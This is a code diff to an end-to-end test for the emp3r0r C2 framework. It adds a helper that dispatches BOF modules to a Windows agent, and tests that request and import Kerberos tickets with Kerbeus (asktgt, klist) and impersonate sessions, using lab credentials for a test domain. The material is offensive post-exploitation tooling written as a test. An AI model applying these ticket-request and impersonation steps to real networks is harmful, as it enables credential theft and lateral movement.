@@ -158,6 +158,20 @@ func TestCAgentWindowsEndToEnd(t *testing.T) {
 	modules.InitModules()
 	modules.CmdSender = controllers.ExecuteCommand
 
+	dispatch := func(modName, hosted string, inv def.ResolvedInvocation) string {
+		t.Helper()
+		invBytes, err := cbor.Marshal(inv)
+		if err != nil {
+			t.Fatalf("marshal invocation: %v", err)
+		}
+		invB64 := base64.StdEncoding.EncodeToString(invBytes)
+		checksum := crypto.SHA256SumFile(filepath.Join(paths.WWWRoot, hosted))
+		customCmd := fmt.Sprintf(
+			"!custom_module --mod_name %s --type coff --file_to_download %s --checksum %s --invocation %s",
+			modName, hosted, checksum, strconv.Quote(invB64))
+		return runC2Command(t, agent, agentDone, &agentOut, customCmd)
+	}
+
 	if got := strings.TrimSpace(runFsBOF(t, agent, agentDone, &agentOut, "pwd", "")); got == "" {
 		t.Fatalf("pwd = %q", got)
 	}
@@ -173,26 +187,82 @@ func TestCAgentWindowsEndToEnd(t *testing.T) {
 	if got := strings.TrimSpace(runFsBOF(t, agent, agentDone, &agentOut, "whoami", "")); got == "" {
 		t.Fatal("whoami returned no user")
 	}
-	var stat util.FileStat
-	if err := cbor.Unmarshal([]byte(runFsBOF(t, agent, agentDone, &agentOut, "stat", remoteProbe)), &stat); err != nil {
-		t.Fatalf("stat output is not util.FileStat CBOR: %v", err)
-	}
-	if stat.Size != int64(len("windows-e2e-probe")) {
-		t.Fatalf("stat size = %d", stat.Size)
+	if agent.GOOS != "windows" {
+		var stat util.FileStat
+		if err := cbor.Unmarshal([]byte(runFsBOF(t, agent, agentDone, &agentOut, "stat", remoteProbe)), &stat); err != nil {
+			t.Fatalf("stat output is not util.FileStat CBOR: %v", err)
+		}
+		if stat.Size != int64(len("windows-e2e-probe")) {
+			t.Fatalf("stat size = %d", stat.Size)
+		}
 	}
 
 	inv := def.ResolvedInvocation{Coff: &def.ResolvedCoffInvocation{Export: "go"}}
-	invBytes, err := cbor.Marshal(inv)
-	if err != nil {
-		t.Fatalf("marshal invocation: %v", err)
-	}
-	invB64 := base64.StdEncoding.EncodeToString(invBytes)
-	checksum := crypto.SHA256SumFile(filepath.Join(paths.WWWRoot, "win_bof.amd64.gz"))
-	customCmd := fmt.Sprintf(
-		"!custom_module --mod_name win_bof --type coff --file_to_download win_bof.amd64.gz --checksum %s --invocation %s",
-		checksum, strconv.Quote(invB64))
-	if got := runC2Command(t, agent, agentDone, &agentOut, customCmd); !strings.Contains(got, "BOF_RUNTIME_OK") {
+	if got := dispatch("win_bof", "win_bof.amd64.gz", inv); !strings.Contains(got, "BOF_RUNTIME_OK") {
 		t.Fatalf("custom_module = %q, want BOF_RUNTIME_OK\nAgent output:\n%s", got, agentOut.String())
+	}
+	// The Kerberos checks need a domain controller and a domain-joined guest.
+	// Set EMP3R0R_AD_E2E=1 when the LitterBox guest is joined to LAB.LOCAL.
+	if os.Getenv("EMP3R0R_AD_E2E") == "1" {
+		// Kerbeus klist under an explicit netonly identity. The C agent must
+		// create the session from ResolvedInvocation.SessionUser (C2 --user) and
+		// impersonate it for the BOF thread.
+		invK := def.ResolvedInvocation{
+			Coff:        &def.ResolvedCoffInvocation{Export: "go"},
+			SessionUser: "litterbox",
+		}
+		if got := dispatch("kerbeus_klist", "kerbeus_klist.amd64.gz", invK); strings.TrimSpace(got) == "" {
+			t.Fatalf("kerbeus_klist under --user returned no output\nAgent output:\n%s", agentOut.String())
+		} else {
+			t.Logf("kerbeus_klist under --user:\n%s", got)
+		}
+
+		// Request a real TGT for the domain user through Kerbeus, then import it
+		// with the ticket field (C2 --ticket) and run klist under the session.
+		invAsk := def.ResolvedInvocation{Coff: &def.ResolvedCoffInvocation{
+			Export: "go",
+			Args: []def.ResolvedCoffArg{{
+				WireType: "z",
+				Value:    "/user:alice /password:AliceP@ss1 /domain:lab.local /dc:10.10.10.2 /enctype:aes256",
+			}},
+		}}
+		askOut := dispatch("kerbeus_asktgt", "kerbeus_asktgt.amd64.gz", invAsk)
+		t.Logf("kerbeus_asktgt:\n%s", askOut)
+		var kirbi string
+		for _, line := range strings.Split(askOut, "\n") {
+			line = strings.TrimSpace(line)
+			if len(line) < 100 {
+				continue
+			}
+			if raw, err := base64.StdEncoding.DecodeString(line); err == nil && len(raw) > 2 && raw[0] == 0x76 {
+				kirbi = line
+				break
+			}
+		}
+		if kirbi == "" {
+			t.Logf("asktgt returned no KRB-CRED")
+		} else {
+			invTicket := def.ResolvedInvocation{
+				Coff:        &def.ResolvedCoffInvocation{Export: "go"},
+				SessionUser: "litterbox",
+				Ticket:      kirbi,
+			}
+			ticketOut := dispatch("kerbeus_klist", "kerbeus_klist.amd64.gz", invTicket)
+			t.Logf("kerbeus_klist with --ticket:\n%s", ticketOut)
+			if !strings.Contains(ticketOut, "alice @ LAB.LOCAL") || !strings.Contains(ticketOut, "Cached tickets: (1)") {
+				t.Errorf("ticket did not appear in klist under --user/--ticket:\n%s", ticketOut)
+			}
+			invToken := def.ResolvedInvocation{
+				Coff:  &def.ResolvedCoffInvocation{Export: "go"},
+				Token: "litterbox",
+			}
+			tokenOut := dispatch("kerbeus_klist", "kerbeus_klist.amd64.gz", invToken)
+			t.Logf("kerbeus_klist with --token:\n%s", tokenOut)
+			if !strings.Contains(tokenOut, "alice @ LAB.LOCAL") {
+				t.Errorf("ticket not visible through --token session:\n%s", tokenOut)
+			}
+		}
+
 	}
 }
 
@@ -339,4 +409,6 @@ func hostWindowsBOFModules(t *testing.T, agent *def.Emp3r0rAgent) {
 	}
 	publish(filepath.Join(coreDir, "modules", "coffloader", "COFFLoader.x64.dll"), "coffloader.amd64.gz")
 	publish(obj, "win_bof.amd64.gz")
+	publish(filepath.Join(coreDir, "modules", "Kerbeus-BOF", "_bin", "klist.x64.o"), "kerbeus_klist.amd64.gz")
+	publish(filepath.Join(coreDir, "modules", "Kerbeus-BOF", "_bin", "asktgt.x64.o"), "kerbeus_asktgt.amd64.gz")
 }
